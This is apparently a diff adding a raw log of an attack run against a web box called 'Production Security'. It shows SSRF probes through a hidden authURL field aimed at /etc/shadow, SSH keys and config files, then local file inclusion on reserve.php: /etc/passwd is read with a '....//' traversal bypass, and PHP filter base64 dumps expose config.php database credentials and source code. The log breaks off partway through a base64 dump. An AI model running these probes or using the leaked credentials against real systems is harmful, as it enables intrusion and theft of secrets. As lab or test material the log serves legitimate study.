@@ -1,0 +1,653 @@
+==========================================
+  PHASE 2A ? SSRF on port 5000 /login
+==========================================
+
+[*] Check /login page source (find authURL param)...
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+-------------------------------------------
+[*] SSRF ? file:///etc/passwd
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+-------------------------------------------
+[*] SSRF ? file:///etc/shadow
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+-------------------------------------------
+[*] SSRF ? POST method (in case GET doesn't work)
+<!doctype html>
+<html lang=en>
+<title>500 Internal Server Error</title>
+<h1>Internal Server Error</h1>
+<p>The server encountered an internal error and was unable to complete your request. Either the server is overloaded or there is an error in the application.</p>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+-------------------------------------------
+[*] SSRF ? read app configs
+
+[*] SSRF => file:///var/www/html/config.php
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///var/www/html/index.php
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///var/www/html/reserve.php
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///opt/app/.env
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///opt/app/config.py
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///opt/app/app.py
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///etc/apache2/sites-enabled/000-default.conf
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///home
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+[*] SSRF => file:///root/.ssh/id_rsa
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+-------------------------------------------
+[*] SSRF ? hit internal services
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login - Production Security</title>
+    <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+    <div class="container">
+        <h2>Login Portal</h2>
+        
+        <p class="message">Development in process</p>
+        
+        <form method="POST" action="/login">
+            <div class="field">
+                <label for="username">Username</label>
+                <input type="text" id="username" name="username" placeholder="Enter username" required>
+            </div>
+            <div class="field">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" placeholder="Enter password" required>
+            </div>
+            <input type="hidden" name="authURL" value="http://127.0.0.1:8081">
+            <button type="submit" class="btn">Login</button>
+        </form>
+        <p><a href="/forgot-password">Forgot Password?</a></p>
+    </div>
+</body>
+</html>
+==========================================
+  PHASE 2B ? LFI on port 80 /reserve.php
+==========================================
+
+[*] Basic LFI tests...
+--- reservation=/etc/passwd ---
+<pre>root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:997:997:systemd Time Synchronization:/:/usr/sbin/nologin
+dhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false
+messagebus:x:101:102::/nonexistent:/usr/sbin/nologin
+systemd-resolve:x:992:992:systemd Resolver:/:/usr/sbin/nologin
+pollinate:x:102:1::/var/cache/pollinate:/bin/false
+polkitd:x:991:991:User for polkitd:/:/usr/sbin/nologin
+syslog:x:103:104::/nonexistent:/usr/sbin/nologin
+uuidd:x:104:105::/run/uuidd:/usr/sbin/nologin
+tcpdump:x:105:107::/nonexistent:/usr/sbin/nologin
+tss:x:106:108:TPM software stack,,,:/var/lib/tpm:/bin/false
+landscape:x:107:109::/var/lib/landscape:/usr/sbin/nologin
+fwupd-refresh:x:989:989:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin
+usbmux:x:108:46:usbmux daemon,,,:/var/lib/usbmux:/usr/sbin/nologin
+sshd:x:109:65534::/run/sshd:/usr/sbin/nologin
+mysql:x:110:110:MySQL Server,,,:/nonexistent:/bin/false
+caddy:x:999:988:Caddy web server:/var/lib/caddy:/usr/sbin/nologin
+james:x:1001:1001::/home/james:/bin/sh
+auth:x:1002:1002::/home/auth:/bin/sh
+ava:x:1003:1003::/home/ava:/bin/sh
+ubuntu:x:1004:1004:Ubuntu:/home/ubuntu:/bin/bash
+ </pre>
+
+
+
+--- reservation=../../../etc/passwd ---
+<pre> </pre>
+
+
+
+--- reservation=....//....//....//etc/passwd ---
+<pre>root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:997:997:systemd Time Synchronization:/:/usr/sbin/nologin
+dhcpcd:x:100:65534:DHCP Client Daemon,,,:/usr/lib/dhcpcd:/bin/false
+messagebus:x:101:102::/nonexistent:/usr/sbin/nologin
+systemd-resolve:x:992:992:systemd Resolver:/:/usr/sbin/nologin
+pollinate:x:102:1::/var/cache/pollinate:/bin/false
+polkitd:x:991:991:User for polkitd:/:/usr/sbin/nologin
+syslog:x:103:104::/nonexistent:/usr/sbin/nologin
+uuidd:x:104:105::/run/uuidd:/usr/sbin/nologin
+tcpdump:x:105:107::/nonexistent:/usr/sbin/nologin
+tss:x:106:108:TPM software stack,,,:/var/lib/tpm:/bin/false
+landscape:x:107:109::/var/lib/landscape:/usr/sbin/nologin
+fwupd-refresh:x:989:989:Firmware update daemon:/var/lib/fwupd:/usr/sbin/nologin
+usbmux:x:108:46:usbmux daemon,,,:/var/lib/usbmux:/usr/sbin/nologin
+sshd:x:109:65534::/run/sshd:/usr/sbin/nologin
+mysql:x:110:110:MySQL Server,,,:/nonexistent:/bin/false
+caddy:x:999:988:Caddy web server:/var/lib/caddy:/usr/sbin/nologin
+james:x:1001:1001::/home/james:/bin/sh
+auth:x:1002:1002::/home/auth:/bin/sh
+ava:x:1003:1003::/home/ava:/bin/sh
+ubuntu:x:1004:1004:Ubuntu:/home/ubuntu:/bin/bash
+ </pre>
+
+
+
+[*] PHP filter ? base64 encode config.php
+<pre>PD9waHAKCiRzZXJ2ZXIgPSAibG9jYWxob3N0IjsKJERCVXNlciA9ICJwcm9kdWN0aW9uREJVc2VyIjsKJERCUGFzc3dvcmQgPSAicHJvZHVjdGlvbkRCUGFzc3dvcmQwISI7CiREQk5hbWUgPSAicHJvZHVjdGlvbiI7Cgp0cnl7CiAgICAkY29ubiA9IG15c3FsaV9jb25uZWN0KCRzZXJ2ZXIsICREQlVzZXIsICREQlBhc3N3b3JkLCAkREJOYW1lKTsKfQoKY2F0Y2ggKG15c3FsaV9zcWxfZXhjZXB0aW9uICRlKSB7CiAgICBlY2hvICJDb3VsZCBub3QgY29ubmVjdCIgLiAkZS0+Z2V0TWVzc2FnZSgpOwp9Cj8+ </pre>
+
+
+
+[*] PHP filter ? base64 encode reserve.php
+<pre>PD9waHAKCmlmKCRfU0VSVkVSWydSRVFVRVNUX01FVEhPRCddID09ICJQT1NUIil7CiAgICAkY29tcGFueU5hbWUgPSBmaWx0ZXJfaW5wdXQoSU5QVVRfUE9TVCwiQ29tcGFueU5hbWUiLCBGSUxURVJfU0FOSVRJWkVfU1BFQ0lBTF9DSEFSUyk7CiAgICAkRGV0YWlscyA9IGZpbHRlcl9pbnB1dChJTlBVVF9QT1NULCJEZXRhaWxzIiwgRklMVEVSX1NBTklUSVpFX1NQRUNJQUxfQ0hBUlMpOwogICAgJERhdGUgPSBmaWx0ZXJfaW5wdXQoSU5QVVRfUE9TVCwiRGF0ZSIsIEZJTFRFUl9TQU5JVElaRV9TUEVDSUFMX0NIQVJTKTsKICAgIAogICAgJGVudHJ5ID0gIj09PSBTZWN1cml0eSBDaGVjayBSZXNlcnZhdGlvbiA9PT1cbiIKICAgIC4gIkNvbXBhbnkgTmFtZTogJGNvbXBhbnlOYW1lXG4iCiAgICAuICJEZXRhaWxzOiAkRGV0YWlsc1xuIgogICAgLiAiRGF0ZTogJERhdGVcbiIKICAgIC4gIlN1Ym1pdHRlZCBhdDogIiAuIGRhdGUoIlktbS1kIEg6aTpzIikgLiAiXG4iCiAgICAuICItLS0tLS0tLS0tLS0tLS0tLS0tLS0tLS1cblxuIjsKCgogICAgJGhhc2ggPSBtZDUoJGNvbXBhbnlOYW1lKTsKICAgICRmaWxlTmFtZSA9ICRjb21wYW55TmFtZSAuICItIiAuICRoYXNoIC4gIi50eHQiOyAKICAgIGZpbGVfcHV0X2NvbnRlbnRzKF9fRElSX18gLiAnLycgLiAkcmVzZXJ2YXRpb25zIC4gJGZpbGVOYW1lLCAkZW50cnkpOwogICAgaGVhZGVyKCdMb2NhdGlvbjogcmVzZXJ2ZS5waHA/cmVzZXJ2YXRpb249Jy51cmxlbmNvZGUoJGZpbGVOYW1lKSk7CiAgICBleGl0Owp9CgppZiAoJF9TRVJWRVJbJ1JFUVVFU1RfTUVUSE9EJ10gPT0gIkdFVCIgJiYgaXNzZXQoJF9HRVRbJ3Jlc2VydmF0aW9uJ10pKXsKCiAgICAkcmVzZXJ2YXRpb24gPSAgc3RyX3JlcGxhY2UoJy4uLycsICcnLCAkX0dFVFsncmVzZXJ2YXRpb24nXSk7Cn0/Pgo8cHJlPjw/cGhwIGluY2x1ZGUoJHJlc2VydmF0aW9uKTsgPz4gPC9wcmU+CgoK </pre>
+
+
+
+[*] PHP filter ? base64 encode index.php
+<pre>PCFET0NUWVBFIEhUTUw+DQo8IS0tDQoJU3RlbGxhciBieSBIVE1MNSBVUA0KCWh0bWw1dXAubmV0IHwgQGFqbGtuDQoJRnJlZSBmb3IgcGVyc29uYWwgYW5kIGNvbW1lcmNpYWwgdXNlIHVuZGVyIHRoZSBDQ0EgMy4wIGxpY2Vuc2UgKGh0bWw1dXAubmV0L2xpY2Vuc2UpDQotLT4NCjxodG1sPg0KCTxoZWFkPg0KCQk8dGl0bGU+UHJvZHVjdGlvbiBTZWN1cml0eTwvdGl0bGU+DQoJCTxtZXRhIGNoYXJzZXQ9InV0Zi04IiAvPg0KCQk8bWV0YSBuYW1lPSJ2aWV3cG9ydCIgY29udGVudD0id2lkdGg9ZGV2aWNlLXdpZHRoLCBpbml0aWFsLXNjYWxlPTEsIHVzZXItc2NhbGFibGU9bm8iIC8+DQoJCTxsaW5rIHJlbD0ic3R5bGVzaGVldCIgaHJlZj0iYXNzZXRzL2Nzcy9tYWluLmNzcyIgLz4NCgkJPG5vc2NyaXB0PjxsaW5rIHJlbD0ic3R5bGVzaGVldCIgaHJlZj0iYXNzZXRzL2Nzcy9ub3NjcmlwdC5jc3MiIC8+PC9ub3NjcmlwdD4NCgk8L2hlYWQ+DQoJPGJvZHkgY2xhc3M9ImlzLXByZWxvYWQiPg0KDQoJCTwhLS0gV3JhcHBlciAtLT4NCgkJCTxkaXYgaWQ9IndyYXBwZXIiPg0KDQoJCQkJPCEtLSBIZWFkZXIgLS0+DQoJCQkJCTxoZWFkZXIgaWQ9ImhlYWRlciIgY2xhc3M9ImFsdCI+DQoJCQkJCQk8c3BhbiBjbGFzcz0ibG9nbyI+PGltZyBzcmM9ImltYWdlcy9sb2dvLnN2ZyIgYWx0PSIiIC8+PC9zcGFuPg0KCQkJCQkJPGgxPlByb2R1Y3Rpb24gU2VjdXJpdHk8L2gxPg0KCQkJCQkJPHA+V2VsY29tZSB0byBzb2Z0d2FyZSBzZWN1cml0eSBzZXJ2aWNlITwvcD4NCgkJCQkJPC9oZWFkZXI+DQoNCgkJCQk8IS0tIE5hdiAtLT4NCgkJCQkJPG5hdiBpZD0ibmF2Ij4NCgkJCQkJCTx1bD4NCgkJCQkJCQk8bGk+PGEgaHJlZj0iI2ludHJvIiBjbGFzcz0iYWN0aXZlIj5JbnRyb2R1Y3Rpb248L2E+PC9saT4NCgkJCQkJCQk8bGk+PGEgaHJlZj0iI2ZpcnN0Ij5Mb2dpbiBQb3J0YWw8L2E+PC9saT4NCgkJCQkJCQk8bGk+PGEgaHJlZj0iI3NlY29uZCI+U2VjdXJpdHkgQ2hlY2s8L2E+PC9saT4NCgkJCQkJCTwvdWw+DQoJCQkJCTwvbmF2Pg0KDQoJCQkJPCEtLSBNYWluIC0tPg0KCQkJCQk8ZGl2IGlkPSJtYWluIj4NCg0KCQkJCQkJPCEtLSBJbnRyb2R1Y3Rpb24gLS0+DQoJCQkJCQkJPHNlY3Rpb24gaWQ9ImludHJvIiBjbGFzcz0ibWFpbiI+DQoJCQkJCQkJCTxkaXYgY2xhc3M9InNwb3RsaWdodCI+DQoJCQkJCQkJCQk8ZGl2IGNsYXNzPSJjb250ZW50Ij4NCgkJCQkJCQkJCQk8aGVhZGVyIGNsYXNzPSJtYWpvciI+DQoJCQkJCQkJCQkJCTxoMj5XaG8gYXJlIHdlPzwvaDI+DQoJCQkJCQkJCQkJPC9oZWFkZXI+DQoJCQkJCQkJCQkJPHA+VE8gQkUgRE9ORS48L3A+DQoJCQkJCQkJCQk8L2Rpdj4NCgkJCQkJCQkJCTxzcGFuIGNsYXNzPSJpbWFnZSI+PGltZyBzcmM9ImltYWdlcy9waWMwMS5qcGciIGFsdD0iIiAvPjwvc3Bhbj4NCgkJCQkJCQkJPC9kaXY+DQoJCQkJCQkJPC9zZWN0aW9uPg0KDQoJCQkJCQk8IS0tIEZpcnN0IFNlY3Rpb24gLS0+DQoJCQkJCQkJPHNlY3Rpb24gaWQ9ImZpcnN0IiBjbGFzcz0ibWFpbiBzcGVjaWFsIj4NCgkJCQkJCQkJPGhlYWRlciBjbGFzcz0ibWFqb3IiPg0KCQkJCQkJCQkJPGgyPkxvZ2luIFBvcnRhbDwvaDI+DQoJCQkJCQkJCTwvaGVhZGVyPg0KCQkJCQkJCQk8dWwgY2xhc3M9ImZlYXR1cmVzIj4NCgkJCQkJCQkJCTxsaT4NCgkJCQkJCQkJCQk8c3BhbiBjbGFzcz0iaWNvbiBzb2xpZCBtYWpvciBzdHlsZTEgZmEtY29kZSI+PC9zcGFuPg0KCQkJCQkJCQkJCTxwPk91ciBsb2dpbiBwb3J0YWwgZm9yIGN1c3RvbWVycyB0byBtYWtlIHRoZSBvcGVyYXRpb24gZWFzaXJlIGFuZCB0cmFja3MgYWxsIHlvdXIgd29yayB3aXRoIHVzLiA8YnI+DQoJCQkJCQkJCQkJCUxvZ2luIHBvcnRhbCBpcyBzdGlsbCBpbiBkZXZlbG9wbWVudCwgc3RheSB0dW5lZCE8L3A+DQoJCQkJCQkJCQk8L2xpPg0KCQkJCQkJCQk8L3VsPg0KCQkJCQkJCQk8Zm9vdGVyIGNsYXNzPSJtYWpvciI+DQoJCQkJCQkJCTwvZm9vdGVyPg0KCQkJCQkJCTwvc2VjdGlvbj4NCg0KCQkJCQkJPCEtLSBTZWNvbmQgU2VjdGlvbiAtLT4NCjxzZWN0aW9uIGlkPSJzZWNvbmQiIGNsYXNzPSJtYWluIHNwZWNpYWwiPg0KCTxoZWFkZXIgY2xhc3M9Im1ham9yIj4NCgkJPGgyPlNlY3VyaXR5IENoZWNrPC9oMj4NCgkJPHA+UmVzZXJ2ZSBhIHNlY3VyaXR5IG1lZXRpbmcgd2l0aCB1cyB0byBkaXNjdXNzIGFuZCBzdHJlbmd0aGVuIHlvdXIgb3JnYW5pemF0aW9u4oCZcyBzZWN1cml0eSBwb3N0dXJlLjwvcD4NCgk8L2hlYWRlcj4NCg0KCTxmb3JtIGFjdGlvbj0icmVzZXJ2ZS5waHAiIG1ldGhvZD0iUE9TVCIgY2xhc3M9ImFjdGlvbnMgc3BlY2lhbCIgc3R5bGU9Im1heC13aWR0aDogNjAwcHg7IG1hcmdpbjogMCBhdXRvOyI+DQoJCTxkaXYgY2xhc3M9ImZpZWxkcyIgc3R5bGU9InRleHQtYWxpZ246IGxlZnQ7Ij4NCgkJCTxkaXYgY2xhc3M9ImZpZWxkIj4NCgkJCQk8bGFiZWwgZm9yPSJuYW1lIj5OYW1lPC9sYWJlbD4NCgkJCQk8aW5wdXQgdHlwZT0idGV4dCIgbmFtZT0ibmFtZSIgaWQ9Im5hbWUiIHBsYWNlaG9sZGVyPSJFbnRlciB5b3VyIG5hbWUiIHJlcXVpcmVkIC8+DQoJCQk8L2Rpdj4NCg0KCQkJPGRpdiBjbGFzcz0iZmllbGQiPg0KCQkJCTxsYWJlbCBmb3I9ImRhdGUiPlByZWZlcnJlZCBEYXRlPC9sYWJlbD4NCgkJCQk8aW5wdXQgdHlwZT0iZGF0ZSIgbmFtZT0iZGF0ZSIgaWQ9ImRhdGUiIHJlcXVpcmVkIC8+DQoJCQk8L2Rpdj4NCg0KCQkJPGRpdiBjbGFzc